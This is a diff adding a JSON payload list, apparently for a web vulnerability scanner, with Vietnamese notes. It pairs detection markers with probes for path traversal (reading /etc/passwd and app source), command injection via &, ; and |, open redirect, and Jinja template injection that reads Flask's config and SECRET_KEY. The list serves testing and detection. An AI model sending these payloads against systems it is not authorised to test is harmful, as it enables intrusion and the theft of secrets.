@@ -1,0 +1,76 @@
+{
+  "name": "common",
+  "description": "Payload cho các nhóm lỗ hổng còn lại: path traversal, command injection, open redirect.",
+  "payloads": [
+    {
+      "id": "lfi-unix-passwd",
+      "payload": "../../../../etc/passwd",
+      "technique": "path_traversal",
+      "marker": "root:",
+      "note": "Dò LFI trên hệ Linux"
+    },
+    {
+      "id": "lfi-relative-app",
+      "payload": "../app.py",
+      "technique": "path_traversal",
+      "marker": "import ",
+      "note": "Thoát một cấp — đọc mã nguồn ngay cạnh thư mục tĩnh"
+    },
+    {
+      "id": "lfi-double-dot",
+      "payload": "....//....//app.py",
+      "technique": "path_traversal",
+      "marker": "import ",
+      "note": "Vượt bộ lọc thay thế ../ bằng rỗng"
+    },
+    {
+      "id": "cmdi-amp",
+      "payload": "127.0.0.1 & echo VULN_MARKER",
+      "technique": "command_injection",
+      "marker": "VULN_MARKER",
+      "note": "Nối lệnh bằng & (Windows và shell POSIX đều hiểu)"
+    },
+    {
+      "id": "cmdi-semicolon",
+      "payload": "127.0.0.1; echo VULN_MARKER",
+      "technique": "command_injection",
+      "marker": "VULN_MARKER",
+      "note": "Nối lệnh bằng ; (POSIX)"
+    },
+    {
+      "id": "cmdi-pipe",
+      "payload": "127.0.0.1 | echo VULN_MARKER",
+      "technique": "command_injection",
+      "marker": "VULN_MARKER",
+      "note": "Nối lệnh bằng pipe"
+    },
+    {
+      "id": "open-redirect-absolute",
+      "payload": "https://example.org/redirected",
+      "technique": "open_redirect",
+      "marker": "example.org",
+      "note": "Domain ngoài tuyệt đối"
+    },
+    {
+      "id": "open-redirect-protocol-relative",
+      "payload": "//example.org/redirected",
+      "technique": "open_redirect",
+      "marker": "example.org",
+      "note": "Protocol-relative — qua mặt kiểm tra bắt đầu bằng http"
+    },
+    {
+      "id": "ssti-jinja-arith",
+      "payload": "{{7*7}}",
+      "technique": "ssti",
+      "marker": "49",
+      "note": "Jinja2/Twig: nếu template engine đánh giá, 7*7 thành 49"
+    },
+    {
+      "id": "ssti-jinja-config",
+      "payload": "{{config}}",
+      "technique": "ssti",
+      "marker": "SECRET_KEY",
+      "note": "Đọc object config của Flask khi template bị đánh giá"
+    }
+  ]
+}
